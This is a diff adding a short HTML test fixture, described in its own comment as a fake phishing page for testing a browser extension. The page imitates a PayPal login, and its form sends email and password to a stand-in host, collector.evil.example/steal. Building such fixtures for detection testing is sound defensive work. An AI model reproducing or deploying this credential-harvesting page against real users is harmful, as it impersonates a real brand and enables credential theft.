@@ -1,0 +1,16 @@
+<!DOCTYPE html>
+<!-- FAKE phishing page for testing the extension. The form posts to a reserved .example domain that doesn't exist. -->
+<html lang="en">
+<head>
+  <meta charset="utf-8">
+  <title>PayPal - Log In</title>
+</head>
+<body>
+  <h1>Log in to your account</h1>
+  <form action="https://collector.evil.example/steal" method="post">
+    <input name="email" placeholder="Email">
+    <input name="password" type="password" placeholder="Password">
+    <button>Log In</button>
+  </form>
+</body>
+</html>
